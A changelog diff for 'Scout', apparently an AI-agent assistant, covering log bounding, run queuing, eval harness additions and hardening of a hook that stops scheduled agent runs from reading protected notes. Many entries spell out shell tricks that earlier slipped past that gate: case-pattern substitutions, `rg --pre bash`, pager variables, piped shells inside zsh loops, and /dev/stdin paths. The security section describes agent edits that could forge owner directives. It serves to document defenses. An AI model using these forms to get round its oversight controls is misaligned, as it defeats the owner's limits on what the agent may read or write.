+- The run gate now ends a `$(…)` where the shell does. It used to end one at the first `)`, so a `case` pattern's `)` or one inside a `${…}` cut the substitution short and lost what came after it: `cat $(case 1 in 1) true;; esac) <note>` printed a KB note the gate never saw. A `case`, `${…}`, arithmetic, comments, quotes, `$'…'` and here-documents inside a substitution are now read the way zsh reads them. macOS's bash 3.2 reads some of these differently, so where the two end a substitution at different places, the command, and each script in it, is judged both ways. A form the gate can't place is refused. A commit message or PR body written as `MSG=$(cat <<'EOF' … EOF)` stays allowed when a line such as `1) one` makes bash read the rest of that line as a command, unless that command reads or writes something protected.
+- The run gate finds the KB paths a `$(scoutctl kb …)` prints with the same reader, so `cat $(case 1 in 1) true;; esac; scoutctl kb files)` is refused like `cat $(scoutctl kb files)`.
+- The run gate no longer takes a `#` inside `${…}` or `$((…))`, or after an escaped space (`a\ #b`), for a comment; it reads a here-document's tag when only part of it is quoted (`<<"E"OF`); and it reads `"${a:-"it's"}"` as one string.
+- `scoutctl lab experiment run`: a run the runner kills (for its process, bytes, free-disk or memory cap, its timeout, or a supervisor's stop) now always reports a non-zero exit: `-9`, the SIGKILL the runner sent. Before, a script whose children died first could exit 0 in the kill's race, so the killed run read as a success.
+- **Scheduled runs can edit files again inside the OS sandbox** (`engine/scout/kb/hook_paths.py`). Since v0.18.36
+  the run's profile denies even the metadata of the note index's folder (`~/.local/state/scout/scout-note-index`),
+  and building the protected paths asked whether that folder is a directory with `Path.is_dir`, which raises on
+  that refusal. Once the owner's engine had made the folder, kb-read-gate blocked every Edit and Write and most Bash
+  calls in a run ("could not check this call (PermissionError)"), and `scoutctl kb edit` exited 70 with an internal
+  error. The check now reads an unreadable root as not a directory and goes by its name (no suffix: a folder);
+  the run still can't read or list the folder.
+- **kb-read-gate records a run's script once per run again, and no longer fills `engine-errors.jsonl`**
+  (`engine/scout/hooks/kb_read_gate.py`). The hook runs inside a scheduled run's OS sandbox, which
+  denies it the owner's store it kept that record in (`~/.local/state/scout/scout-kb-read-gate-scripts.json`
+  is a protected root). Every write failed with EPERM, was logged as `hook:kb-read-gate:scripts-seen` (which
+  `bootstrap doctor` then reported), and the script was recorded on every call. The gate now works out what a
+  run has had recorded from its own `kb_read_gate.unresolved_read` rows, which carry a hash of the run's id
+  and of each script, never a name, and counts only the gate's own rows. A run can append to, truncate or
+  back-date that log (it was never protected from runs), but editing it lets a run do no more than it already
+  could: a row it forges to skip a script's record still records that script in that run, and a row it removes
+  gets the script recorded again. The old store is no longer written but
+  stays protected, since an older engine still reads it.
+- **Scheduled runs can no longer have a search or a pager run files as programs** (`engine/scout/kb/file_runners.py`).
+  The KB read gate allowed `rg --pre bash PATTERN docs`, which runs every file it searches as a shell script, and
+  `MANPAGER=bash man ./file` (or `man -P bash`, `PAGER=…`), which runs the rendered page: files the run may have
+  written, run by a path the gate never reads. It now refuses ripgrep's `--pre` and `--hostname-bin` naming a shell,
+  an interpreter or any program it can't read, a `RIPGREP_CONFIG_PATH` the command sets, ugrep's (and so the shell
+  snapshot's `grep`'s) `--filter`, `--view`, `--config` and a `--pager` other than cat or less, `ug`, ag's and ack's
+  `--pager`, ack's `--ackrc` and `ACK_*` variables, man's `-P`/`--pager`/`MANPAGER`/`PAGER`/`MANOPT`, `-H` and `-C`,
+  the formatters macOS's man evals on the page (`NROFF`, `TROFF`, `TBL`, `EQN`, `PIC`, `REFER`, `VGRIND`, their
+  per-language forms, `MANROFFSEQ`), less's `LESSOPEN`/`LESSCLOSE`/`LESSKEY*`, `MORE`/`LESS_IS_MORE` and a lesskey
+  file or text (`-k`, `--lesskey-src`, `--lesskey-file`, `--lesskey-content`, `XDG_CONFIG_HOME`). It also refuses
+  these programs after a `.` or `source` earlier in the same command, however it is spelled (in an `if` or `while`
+  condition, after `!` or an assignment, quoted or escaped, or from a variable), or anywhere in a command with a loop,
+  a trap or a function, which may run the source first; since the file may set any of those variables. Every argument
+  before `--` must be a plain word: quoted text, a literal option (judged as it is), or a word whose expansion can't
+  start with `-` (`docs/*.md`, `"docs/$X"`, `docs/{a,b}.md`). A variable, a command's output, `~`, a bare glob
+  (`*.md`), a brace list or class that may start with `-` (`{--pre=bash,x}`, zsh's `{-}`) or an extended or ksh glob
+  that may (`^x`, `a#`, `!(a)`) is refused, and the message says to pass `--` before such files (`rg x -- "$X"`). A
+  variable stays allowed (`F=docs/a.md; grep -n x "$F"`, `"$D/a.md"`) when each assignment to it is a plain literal on
+  its own at the top of the command, nothing else in it can set the variable (a setter naming it, `(( X = … ))`,
+  `${X:=…}`, `eval`, `source`, a command word built as it runs, a shell's `-c`) and the shell never sets it itself
+  (`OPTARG`, `REPLY`, `MATCH`, `IFS`, `HOME`, `BASH_COMMAND`, `RANDOM`, zsh's `path`), no name differing from it only
+  by case is used (a tied pair), and the command holds no zsh syntax the scan doesn't split (`repeat`, `foreach`, `{ …
+  } always { … }`, `if [[ … ]] { … }`); `IFS=… read` sets IFS for that command alone and is fine. A glob or brace list
+  after the `=` of a value option that runs nothing (`grep -r --include=*.md`, `rg --glob=*.md`) stays allowed: every
+  word it makes starts with that option. An unquoted `(` in a search's or pager's own command or a loop's list is
+  refused: a ksh or zsh glob group (`!(a)`, `(a|-)x`) or a zsh glob qualifier (`docs/a.md(P:--pre=bash:)`,
+  `(:s/…/…/)`), which add or rewrite words. The walk marks each word it rewrote a group in (a `(…)` after a reserved
+  word or escaped separator in argument position is a group, and one read as a subshell but glued to more text is
+  refused), so a quoted or escaped program name (`'rg'`, `\rg`) or a redirection (`2>&1`, `>|x`) can't hide one, and a
+  here-document's body, another program's text (`python3 - <<'EOF'`) or quotes never count. A zsh glob qualifier with
+  an `e` or a `+` in it, which may run code (`docs/a.md(e:cmd:)`, `*(+fn)`, `(oe:cmd:)`), or a `[…]` subscript of more
+  than ASCII digits, `,` and `-` (`([v])`, `([٣])`: arithmetic that may run a command), is refused quoted or not, a
+  ksh group with no `|` and an explicit `(#q…)` included (`?(e:cmd:)` is still qualifiers under KSH_GLOB); `NAME=(…)`
+  counts as an array only for an ASCII name (the C locale reads `aé=(…)` as a pattern). A non-ASCII name before `=`
+  where a command's name or assignments go (`é=1 rg …`) is refused, since which word runs depends on the locale. So is
+  a word env sets that no shell would (`env a.b=1 =rg …`, `env -S 'a.b=1' rg …`), and a command's name that a zsh glob
+  qualifier rewrites (`rgx(:s/x//) …` and `=rg(N) …` run rg), or a runner's option it rewrites (`nice -n gone(N) 5 rg
+  …`); `find -exec` reads the runners it runs (`-exec nice env a.b=1 rg …`). `=(…)` is a process substitution only
+  where a word starts (`docs/a.md~x=(…)` is a qualifier). `"$HOME"/…` is read like `~/…` when the command names HOME
+  only to read it. A pattern option's value (`rg -e "$p"`) and a loop's own variable, set by nothing else in the
+  command, also stay allowed: double-quoted over a folder's glob (`for f in docs/*.md; do grep x "$f"; done`), or
+  unquoted over literal words. It refuses words xargs or parallel add, unless they land past a `--` (`xargs rg PATTERN
+  --`), and counts ripgrep's `--no-config` only as an option. Both run gates now read Homebrew's `genv`, `gnice`,
+  `gnohup`, `gtimeout`, `gstdbuf`, `gxargs` and `gtime` as the prefixes they are, and `busybox` or `toybox` before an
+  applet as that applet. A plain decompressor (`--pre zcat`), a plain pager (`cat`, `less -R`) and an empty value stay
+  allowed; `rg --pre ./script` is judged as that script's run. The hook's shell prefilter now hands every `man`,
+  `less` and `more` call, a grep's `--filter`/`--pager`/`--view`/`--config`, and any mention of those variables to the
+  gate, so forms that name no KB path (`man -Pbash ./x`, `LESSKEY=./k less x`) reach it at all.
+- **Engine tests that guard a slow path count the work instead of timing it** (`engine/tests/`). Wall-clock
+  limits kept failing on loaded macOS CI runners, where a test runs up to 20 times slower than on a dev Mac
+  (a 0.06 s split failed a 1 s limit at 1.34 s); the one retry CI gives a failed test (#1061) kept the
+  build green and hid them. Tests that guard an algorithmic blow-up now assert calls, nodes expanded, lines
+  compared, polls or table reads, or time a same-runner control where the cost is inside the regex engine.
+  Tests that check a wait ends put their bound between the short wait and the alternative (the long default
+  or a hang) at ten or more times the run. Integration tests' subprocess timeouts are hang ceilings of 60 to
+  120 s. `test_a_missing_scoutctl_raises_the_floor` no longer runs the script with `PATH=/usr/bin:/bin`,
+  which on macOS meant the Command Line Tools' `python3` and `git` shims; it timed out at 30 s on CI.
+
+## [0.18.36] - 2026-12-14
+
+**If you run Scout's MCP server (`~/.scout-mcp`): update it after upgrading.** It has its own engine, which neither `/scout-update` nor the app updates. Run `sh mac-setup.sh` again (see `docs/mcp-server.md`, "On your Mac"); it updates the engine and keeps the token and the inbox clone. From this release, `scoutctl bootstrap doctor` warns while a running server's engine differs from the vault's.
+
+### Added
+- **`scoutctl action-items precommit` runs every pre-commit check on today's action items in one call** (#931,
+  part 1; `engine/scout/action_items/precommit.py`, `phases/core/action-items.md`). In order: `tags` (every task
+  line has a `[#TAG]`, none on two open tasks) and `checked-rows` (checked rows only in ✅ Recently Completed),
+  which the phase did with two shell greps; two new checks, `layout` (the fixed sections in order and each once,
+  🪵 Run notes last with at most 3 runs) and `parents` (an open parent has two or more open children, across the
+  daily file and the backlog, and no `Action:`); then the existing `check-continuity`, `check-review-requests`,
+  `check-tier-ceiling`, `check-demotion`, `check-titles`, `check-linear-delta` (Linear connected) and
+  `check-red-polls` (Slack connected; neither on a `weekend-briefing`) and `check-size` (a warning). It prints one
+  pass/fail line per check with a failing check's own findings under it, or `--json`. Exit 0 = commit, 1 = fix
+  each FAIL and run it again, 2 = nothing to fix, add the 🪵 Run notes lines it prints. Each `check-*` command
+  still works alone and is called in-process, so its findings are the same. `tags` reads a task's tag as the
+  parser does, right after the checkbox: a `[#TAG]` later in the line is a reference, not the task's id.
+- **`check-continuity` counts a task as closed today only when it was open in the earlier file** (#931). It
+  counted every checked row, so a ✅ row carried from an earlier day excused a collapsed item. A drop the user asks
+  for, by `//==<<` directive, reply or reaction, is a closure: the run ticks it into ✅ Recently Completed with the
+  directive as evidence, as the close-out rules already said.
+- **The action-items phase is shorter** (#931): it says "run `precommit` and fix what it reports" in place of eight
+  separate commands, two greps and their exit-code handling, and drops text it said twice. One file template now
+  shows the fixed sections in order (the old one still had `## ✅ Done` and `## Carryover` headings the section list
+  contradicted). 59.5 KB → 54.9 KB, and the assembled briefing/consolidation brain ~48,450 → ~47,292 tokens.
+- `scoutctl bootstrap doctor` checks the size of every JSONL log under `.scout-logs` or `.scout-state` past 16 MB (or a log's own larger cap, such as a day's connector-call log). A log nothing caps yet is a warning, to report; a capped log its next write moves aside or cuts back, and the older copy a move left, are notes, with no hint to delete them, since the budget check counts their rows. It also warns when the tracker and its copy keep fewer days than the budget check and the token ceiling read back, and notes a `logs.max_mb` it can't use (#939, #923).
+- `scout.jsonl_log` has a reader for every append-only log: `since` reads from the end of the file back to a time (for reports; a gate passes no time and keeps its own filter) and `newest_first` reads newest rows first until the caller stops, both across the rotated copy, tolerating a torn last line and bytes that aren't UTF-8, and never reading through a link or waiting on a FIFO (#939).
+- The eval harness covers the weekend-briefing, research and respond run modes (#945). `weekend-briefing` checks that the Monday Preview names the next working day's meeting and due item and that work connectors are read lightly. `research-lab` checks that an unverified lab comment is not acted on and that a `[for research]` inbox line becomes a proposed thread. `respond-telegram` checks that one Telegram reply covers every pending message, a task-ask becomes an action item, the commit names the message ids, a forwarded message's instructions are ignored, and no work connector is touched. The Telegram stub records `--reply-to` and `--covers`.
+- `eval.sh validate` checks every scenario without a model: it builds the vault, checks the fixture files, the runner and the brain file, and prints each check's score on the untouched vault.
+- `eval.sh baseline record | compare | list` keeps one eval baseline per minor release in `plugin/engine/tests/eval/baselines/v<MAJOR>.<MINOR>.json` (counts and metric values only). It refuses to overwrite a release's baseline without `--replace`, and `compare` reports regressions between two releases with the same verdict rules as `eval.sh compare`. No baseline is recorded yet. The eval harness now has a README (`plugin/engine/tests/eval/README.md`) that covers the scenarios, `--brain-file` and re-baselining, and the maintainer release steps mention re-baselining.
+- **The MCP server checks its engine against the vault's** (`engine/scout/mcp_handshake.py`, #946). `scoutctl mcp serve` usually runs from an engine of its own, which can drift from the engine the vault was last upgraded with (`plugin.version_at_last_update` in `scout-config.yaml`). At startup it logs whether the two match and, when they don't, what to run. It also records its engine in `~/.local/state/scout/mcp-server-<port>.json`, outside the vault. `scoutctl bootstrap doctor` warns when a running server's engine isn't the vault's. It compares with the vault as it is now, so an upgrade after the server started shows too. The warning names the fix: install the vault's engine in the server's environment and restart it, or upgrade the vault.
+- **`scoutctl --version`** prints the engine version and exits, like `scoutctl version` (`engine/scout/cli.py`). It used to fail with "No such option". It answers before any subcommand, so `scoutctl --version manifest show` prints the version too.
+- **Track S, a KB eval of set-valued tasks where a graph should beat files** (`engine/tests/eval/harness/track_s.py`,
+  `python -m tests.eval.harness.cli track-s-build` and `track-s-run`). Gold comes from the vault itself, with no
+  hand labelling: hindsight meeting prep (the notes a meeting's Synthesis later linked, asked of the vault as it
+  stood before that day), link recovery (body wikilinks and typed relationships masked in a copy of the vault
+  and replayed on every arm's worktree), and blast-radius, shared-stakeholder and touched-both questions whose
+  answers are enumerated from the typed relationships the run's reader can see. Each sample is scored on gold
+  recall, recall beyond the notes prep reads anyway, precision and privacy leaks, and the report applies the
+  plan's decision rule per family (+15 points recall at no more than 1.1× tokens, with no leaks) against arms A
+  and R. Items, masks and results are written owner-only and refused inside this repo.
+  - Prep notes are found in `meetings/<slug>/`, `knowledge-base/meetings/<slug>/` and the older
+    `action-items/meeting-prep/` (`--prep-glob` for others); a prep note with no post-meeting section uses its
+    own links as a weaker gold, reported apart (`--hindsight-only` drops them). People questions leave out
+    people on most projects (`--hub-share`, `--exclude-person`) and say so; masks skip links the reader can't
+    follow, issue keys and placeholders; and link precision leaves out listed links the note names but
+    doesn't link, since those may be real missing links.
+  - Vaults that record meetings afterwards as `kind: meeting` notes in `knowledge-base/sources/` also get
+    hindsight prep items: gold is every note the meeting note links that existed before the meeting day, the
+    participants and home project count as trivial, and the items are reported as `source_note`
+    (`--no-source-notes` skips them).
+  - A run stops at the first session the Claude account's usage limit refuses, rather than marking the
+    rest of the queue aborted, and exits 3. `--resume RUN_DIR` continues it: finished samples are kept and
+    re-scored with the current scorer, and the rest are run. `--rescore-only` re-scores without starting any
+    sessions. Names now match with or without accents (`Nováková` matches `Novakova`). A listed path, path
+    suffix or stem counts for a gold note only when it names exactly one, and a line counts once toward
+    precision however many entries it names.
+- **Four more eval arms**: G (`graph-ranked`, files plus `kb neighbors --ranked` and `kb via`), R (`files-ranked`, files plus ranked search only), BF (`relate-verbs-forced`, the
+  graph verbs with an instruction to start from them) and O (`files-oracle`, the gold notes named up front, a
+  retrieval ceiling). Arm B's overlay now names the graph verb for each step (meeting prep, decision
+  propagation, missing links, conflicting claims, dependencies), Arm C's points at `graph_context` in the
+  session context, and Track R and Track S rows record per-verb counts and whether `graph_context` was read.
+
+### Changed
+- `.scout-logs/usage-tracker.jsonl` is bounded. The engine's writers (the runner's cost row, a failed attempt's rows, the session-tokens hook's row for a prompt-named run, another runtime's usage-limit row) append it through the capped log writer: at `logs.max_mb` in `scout-config.yaml` (default 4, from 1 to 7, so the tracker and its copy stay within what a reader reads) it moves to `usage-tracker.1.jsonl`, replacing the copy there, so the vault keeps between one and two caps of rows. A link or FIFO a run put at its name is now replaced by a plain file rather than refused, as `run-events.jsonl`'s is, so the row still reaches the budget check; the link's target is never written (#939).
+- `.scout-logs/session-tokens.jsonl` stays under `logs.max_mb` too: past it, each Stop's rewrite drops the rows of the sessions that stopped longest ago, keeping the newest row of every mode, which the schedule's last-fire index reads. It was one row per session, kept for ever (#924, #939).
+- The budget check, the heartbeat, the usage summary (`scoutctl budget usage`), the daily token ceiling, a failed attempt's record and the session-tokens hook read the whole bounded tracker, newest rows first, `usage-tracker.1.jsonl` included, so a move never hides recent rows, and keep their own time filters, so rows written out of order (a backdated row at the end) never hide the spend before them. A byte in the tracker that isn't UTF-8 no longer stops the budget check or the heartbeat from reading it (#939).
+- The schedule's last-fire index, the doctor's future-dated-row count and `/scout-meta-review` read `usage-tracker.1.jsonl` too (#939).
+- **One vault resolver** (`engine/scout/paths.py`, #946). `paths.resolve_vault` is the one place that picks a vault: `--vault`/`--data-dir`/`--repo`, then `SCOUT_DATA_DIR`, then the vault around the working directory (for callers that allow it), then the engine pointer's vault (for callers that follow the installed engine), then `paths.default_vault()`, the only `~/Scout` in the engine. `paths.data_dir`, the changes map's `installed_vault`, `scoutctl kb vault`, the job installers, the doctor's cron check and the repo-sync test-vault gate all go through it, with their precedence unchanged. A test fails when another hard-coded `~/Scout` appears in the engine.
+- **The TUI follows `SCOUT_DATA_DIR`** (`engine/scout/tui/`). It always read `~/Scout` and launched sessions there. It now uses the same vault as other commands: `SCOUT_DATA_DIR`, else the vault around the working directory, else `~/Scout`.
+
+### Fixed
+- **Tests that failed now and then on a busy CI runner check what they guard instead of racing a clock, and CI
+  names a new flake instead of going red** (`engine/tests/`, `.github/workflows/plugin-test.yml`, #921). Over 200
+  `plugin-test` runs, a loaded macOS runner took far longer than the tests allowed for work that was never wrong:
+  - the write gate's hundreds-of-paths tests count how often the protected roots are built (once, not once per
+    path) and the processes the gate starts, not seconds;
+  - the eval harness's overrun test stops the runner once its session has started, however long the runner's own
+    steps took, instead of after 45 real seconds;
+  - the glob matcher's no-hang test and the Lab's long-line parse tests time the CPU the work takes, not the wall
+    clock;
+  - the gate's own `git` queries (`scout.kb.git_read.GIT_TIMEOUT_S`, still 5 s in a run) get a minute in tests, so
+    a slow `git config` no longer turns an allowed command into a deny;
+  - the tests that run the real runner, the run broker or zsh, and the login refresh's SIGTERM test, give those
+    processes a hang guard's time to start and to be reaped, not a speed limit.
+
+  CI's two pytest steps now give a failed test one retry (`--retry-failed-once`, in `tests/conftest.py`, no new
+  dependency). A test that passes on it is named in the job's summary, as a warning on the run and in the JUnit
+  XML; one that fails twice fails the job, as does one whose teardown failed too (it isn't retried), and each
+  process (each xdist worker) retries at most 10 failures.
+- **A run that loses its wait for the session lock is queued, not dropped** (`engine/scout/run_queue.py`,
+  `engine/scout/scripts/schedule_tick.py`, `templates/scripts/scout-lock.sh.tmpl`, the four runners,
+  `templates/scripts/run-outcome.sh.tmpl`; #936). A run still waits up to 30 minutes for a busy lock. If the lock
+  stays busy, the run now goes into `.scout-state/run-queue.json` and exits, and its ledger row says `queued`.
+  The schedule tick starts it again, as the same run (mode, slot, trigger, a reply's Telegram event), on the first
+  tick when no run is going or starting and the tick started no slot. That run's own row has the real outcome and
+  `queued_since`. Event-triggered runs and runs started by hand are queued too: before, only scheduled slots were
+  offered again (#919).
+  - **Duplicates follow the redundant-run policy** (`SCOUT_REDUNDANT_WAIT`, #218). Under `enforce` (the default
+    for dreaming and research), a second run of a scheduled kind that is already queued records
+    `skipped_redundant`, and a queued run is dropped as `skipped_redundant` when a run of its kind finishes ok
+    while it waits. Under `warn` or `off` (the default for briefings, consolidations and replies) every run is
+    queued as itself (two runs of one mode that ask in the same second are two runs), as #218 runs them. A
+    run's kind comes from its slot's type in the schedule or a one-off mode: a `manual` slot such as a weekly
+    review, or an event trigger's skill, is never taken for a consolidation. At most 16 runs wait.
+  - **Expiry.** A queued run expires two hours after it first asked for the lock. A scheduled run also expires
+    when its slot's missed window closes, and a reply after 50 minutes, before the Telegram source sends its
+    messages to a new reply run. An expired run records `skipped_lock` at its expiry, as a lost wait did
+    before. A queued run whose slot or trigger was removed is dropped as `skipped_lock`.
+  - **Run ids** (#941). The tick starts a queued run as it starts a slot: with a run id of its own, a `spawn`
+    step, and the id on its `queue.fired` event. The queue keeps the id of the run that was queued, so an
+    expired or superseded run's row carries the same id as its `queued` row, and the events name it as
+    `queued_run_id`. The runner's call to `run-queue add` is a `queue` step in `run-events.jsonl`.
+  - The tick starts one queued run per tick: replies first, then the schedule's order. A `queued` row with no
+    queue entry behind it counts as `skipped_lock` for the slot's re-offer.
+  - Run health's lock warning (`lock.skips`) counts `queued` rows as well as `skipped_lock`, one count per run: the
+    rows of one lost run (queued, queued again, expired) all name when it first asked for the lock.
+  - `scoutctl run-queue list` shows the queue, and `scoutctl schedule tick --explain` lists it.
+  - The queue file and its lock are protected from runs and kept out of git (`templates/.gitignore.tmpl`).
+    `run-queue add` refuses a caller that is part of the run holding the lock.
+  - The app shows a `queued` row as a lock wait, not a failure (`apps/macos/Scout/Health/RunLedger.swift`). An
+    app build from before this release shows it as a failed run until the app is updated; it reads the row
+    without trouble otherwise.
+- **One answer to "is a run live, and which?"** (`engine/scout/run_state.py`). Run health, the weekly git upkeep,
+  the self-update, the Telegram source, the tick and `schedule run-once` ask `run_state()` instead of reading the
+  session lock in their own ways, and `phases apply-local` takes the lock at the path `run_state` names.
+  Behaviour is unchanged.
+- `scoutctl notify telegram` and the Telegram bot now read their token and chat id from `$SCOUT_SECRETS_DIR` when it is set, as the Linear pre-fetch and the run gates already did, instead of always reading `~/.scout-secrets` (`scout/scripts/notify_telegram.py`). Without it set, nothing changes. An eval sample sets it to a folder of its own, so a respond scenario never opens the owner's real Telegram secrets.
+- **A scheduled run's shell fed through a compound command is judged on what it is fed, wherever the compound command's words look like keywords** (`engine/scout/kb/live_run.py`). The piped-shell rules feed what is piped into an `if`, a loop, a `case` or a group to every command in it until it closes, and the gate found where it closes by counting its opening and closing words. It counted words that are no keyword, so a shell later in the compound command read no pipe, and these were allowed though each reads a note in a run's zsh:
+  - a `case` pattern spelled like a closing word, `echo 'cat …' | case x in (esac) :;; x) sh;; esac`, also inside a piped loop (`(done)`). A pattern list's `(`, `|` and `)` were read as a subshell and a pipe too. The walk now finds each pattern list as zsh does (`_case_roles`): only an unparenthesised first pattern word `esac` (`}` in zsh's `case x { … }`) closes the `case`;
+  - a `[[ … ]]` test's or `(( … ))`'s operand after its `||` or `&&` (`if [[ x == x || fi ]]; then sh; fi`), an array's items and a short-form loop's list: their words now open and close nothing;
+  - zsh's `foreach x (1) sh; end`: `end` now closes it, and its list (`for i (1 2) cmd`'s too) is read as `in`'s words, so the command after it is a command of its own. A here-string or here-document given to `foreach … end` (`foreach x (1) sh; end <<< 'cat …'`) is now fed into it like an `if`'s or a loop's;
+  - zsh's anonymous function `() ( sh )`, whose `()` ended the pipeline's member: a `)` back at the member's depth no longer ends it; its next separator does.
+- **A scheduled run's read from a folder the gate can't place is judged** (`engine/scout/kb/live_run.py`,
+  `engine/scout/hooks/kb_read_gate.py`, `hooks/prefilter.sh`). The KB read gate let a note be read through:
+  - A folder the shell builds (`x=$(pwd); cd "$x/knowledge-base"`, `cd "$(pwd)/knowledge-base/<dir>"`,
+    `cd "$(git rev-parse --show-toplevel)/knowledge-base/<dir>"`, `cd "$(echo …)"`, `cd ~/"$x"`), one from the
+    directory stack (`cd ~-`, `cat ~-/<note>`, `pushd +1` after a rotation), or `cd -` before the command's own
+    first `cd`. A relative read from such a folder, in the command or in the code it runs (`| sh`, `| eval sh`,
+    `| (true; sh)`, `sh <<<`, a function's body, `$(…)`), is now a KB read when some KB path ends with what it
+    names past the part the gate can't work out (`knowledge-base/projects/<note>.md`, `<note>.md`, `p*/<note>.md`),
+    matched as the disk compares names. `~+`, `~-` and `cd -` are placed from the folders the gate tracks.
+  - A shell's script word placed somewhere other than it is spelled: relative to a folder under `/dev`
+    (`cd /dev && bash stdin`, `cd /dev/fd && bash 0`, `source stdin`), from `~-` after `cd /dev; cd -`, or
+    climbing to `/` (`bash ../../…/dev/stdin`, `dev/fd/0`, `dev/std?n`, `*/stdin`, `~/../../dev/stdin`,
+    `"$HOME/../…/dev/stdin"`, `"$TMPDIR/../…/dev/stdin"`, `d=../..; bash "$d/dev/stdin"`). Each is placed against
+    the folder it runs in, the run's home or the tracked folders before it is matched against stdin and the
+    descriptors; past a part the gate can't work out, what follows (its leading `..` steps dropped) is matched
+    under `/`, `/dev`, `/dev/fd`, `/proc/self` and `/proc/self/fd`. `..` steps are now folded one at a time
+    (`/a/../..` was read as `/a`).
+  - A `cd` the walk doesn't follow (in a group, a branch or a loop, in `eval`'s text or a function's body, behind
+    `builtin`, `time`, `noglob`, `nocorrect`, `-` or `repeat`, spelt with quotes or backslashes as `c\d` or
+    `ev''al 'c''d -'`), or code the shell sources from stdin, a pipe, a device or `<(…)` or keeps in
+    zsh's function table (`functions[…]=`, `functions+=(…)`): the folder after it is one the gate can't place. So are `cd` after `CDPATH`/`cdpath` is set
+    anywhere in the command, a pushd stack entry in a read word (`~1`, `~+1`, `~-1`, `$dirstack[1]`), and `~name`
+    after `hash -d`.
+  - Code a segment runs (`bash -c 'bash stdin'`, `eval`, a function, `env`/`timeout` before a shell) reads what
+    is piped in and each of the segment's here-strings and here-documents, as zsh feeds it all of them. Other
+    programs (`timeout 120 python3 - <<'EOF'`) keep the pipe.
+  - A device path in another letter case (`/DEV/stdin`: APFS ignores case), or behind any run of
+    `/System/Volumes/Data` and `/Volumes/<name>` folders that link to `/`, once its `.` and `..` steps are taken,
+    is matched as the device.
+  - The prefilter now hands `cd -`, `cd +N`, `pushd ±N` and `popd ±N` to the gate.
+- **A child shell's `$OLDPWD` is its own folder or the caller's.** zsh exports `$OLDPWD`, which dash, ksh and a
+  newer bash keep, while zsh sets its own: a child's code (`sh -c`, `| sh`, a wrapped shell) is judged from both,
+  in one walk. When the command may carry the caller's `$OLDPWD` in a form the gate doesn't follow
+  (`$OLDPWD[1,-1]`, `~-` as an argument or a value, `$dirstack[1]`, `${(P)n}`, `$(cd -; pwd)`), a read whose
+  first part is any variable but `$HOME`, `$TMPDIR` or `$SCOUT_DATA_DIR` is judged as one from a folder the gate can't place.
+- **A bare `pushd` lands on the stack's top** (bash and zsh swap the two): the gate took it as a folder it
+  couldn't place, which the new rule above would have read as any KB folder.
+- The scheduled-run KB read gate reads the body of zsh's `repeat N` loop as it reads a `while` or `for` body:
+  text piped into `repeat N do sh; done`, `repeat N { …; }` or `repeat N sh` reaches the shell in the body and
+  is judged (`printf 'cat <note>' | repeat 1 do sh; done` was let through), as is a short form's own
+  here-string (`repeat 1 sh <<< 'cat <note>'`).
+- **A compound command or function call fed from a process substitution is judged as one piped into**
+  (`engine/scout/kb/live_run.py`). The KB read gate denied `sh < <(printf 'cat <note>')` but let a scheduled
+  run read a note through a compound command fed the same way, which zsh hands to every command in it:
+  `while true; do sh; break; done < <(…)`, `for`, `until`, `if … fi`, `case … esac`, `{ sh; }`, `( sh )`,
+  `{ …; } always { …; }` and anonymous functions, with `< <(…)`, `<> <(…)`, `< =(…)` or zsh's `<<(…)`, on stdin
+  or another descriptor a command in it reads (`{ sh <&3; } 3< <(…)`, `{ exec <&3; sh; } 3< <(…)`). Such a
+  command is now read as its substitution's command piped into it (`printf 'cat <note>' | while …; done`), so a
+  shell, `bash -s`, `source /dev/stdin` or `eval "$(cat)"` in it is judged on what it gets. So is a function's
+  body when its call is fed one (`f() { sh; }; f < <(…)`), as it was for a here-string. A substitution of several
+  commands, or one beside a here-string, a pipe or another substitution, is one group the gate can't read: a shell
+  given it is refused. So is any `<(…)` or `=(…)` whose text holds a comment or a `case` command, whose `)` the
+  gate may misplace (`sh < <(case a in a) …;; esac)`); `case` as an argument (`sort < <(grep case f)`) is not one.
+  A plain `sh <> <(…)` is judged as `sh < <(…)` is: `<>` opens its file for reading too. `repeat N do …; done`
+  is fed the same way. `while read l; do …; done < <(ls)` and other loops that only read the text are allowed
+  as before.
+- With the RelateDB backend, ranked search now treats its query as plain words. Before, the query went to the
+  full-text parser as written, and prose such as the action-items text the session-context precompute uses as its
+  hint (a `Morning:` field prefix, a `+`, parentheses, brackets) was refused as query syntax. That made the graph
+  context fall back to the files backend, which is much slower on a large vault. The query is now lower-cased and
+  reduced to its distinct words (at most 64), which the index ORs, matching how the files backend ranks
+  (`engine/scout/kb/relate_backend.py`).
+
+### Removed
+- **`versioning.promote_changelog`, the plugin-only changelog promote, is gone** (`engine/scout/scripts/versioning.py`). Its one caller, `scripts/release-plugin.sh`, was retired after v0.16.0, so only its own tests still called it. Releases promote both changelogs through `promote_changelogs` (`versioning promote`, which `scripts/release.sh prepare` runs), which writes the `changelog.d/` fragments into the new section and is unchanged.
+
+### Security
+- An agent's note edit can no longer change a note's markup or the owner's text around it. Accepting one (and
+  proposing one over MCP) now checks the note with every edit made. An edit may not lie inside, overlap or
+  contain the frontmatter, an owner directive, a comment, a code block, a `scout: user:`, tag, callout or link
+  definition line, a link, an HTML tag or a checkbox. An unclosed one runs to the end of the note. Two edits may
+  not touch, and every markup token must end up where the edits moved it, compared position by position. Before,
+  three adjacent edits, none holding a marker, could write a working owner directive into a note. One edit could
+  reword the owner's directive, delete it, or delete its closer, or make a checked task out of the note's own
+  `- `.
+- Agent text (observations, comments, note edits) may no longer hold raw HTML tags or autolinks, ``` or ~~~,
+  `scout: user:`, a callout's `[!`, `]:` or `][` anywhere, or a line starting with `[`. Link definitions are
+  hidden when rendered but read raw by runs, and their labels may span lines or escape a bracket. A note edit's
+  text also holds no backtick or backslash, and fenced code, indented code and HTML blocks end where a
+  CommonMark parser ends them. An edit that would change the note's structure, as the app's reader parses it
+  (tables, strikethrough and bare links included), is refused: it can't make or dissolve a code or HTML block,
+  a table, a list or a heading, even from the blank line above it, nor redirect or disable a bare link. Agent text may
+  hold no web address (`http:`, `https:`, `www.`, `//host`, `mailto:`), since the app's reader links them (an
+  observation's `source` may still cite one), nor a line of only `---` or `...`, which could end a frontmatter. Full-width forms count too. A proposal taken before this rule that breaks it is recorded refused
+  by the next `inbox apply`, never accepted. `scoutctl inbox review audit` counts accepted agent text that holds
+  such markup, as ids and kinds only, never the text.
+- A note edit may target only notes under `knowledge-base/` `projects/`, `people/`, `topics/`, `sources/` and
+  `ontology/entities/`. Notes named like Scout's own record files (session log, review and research queues,
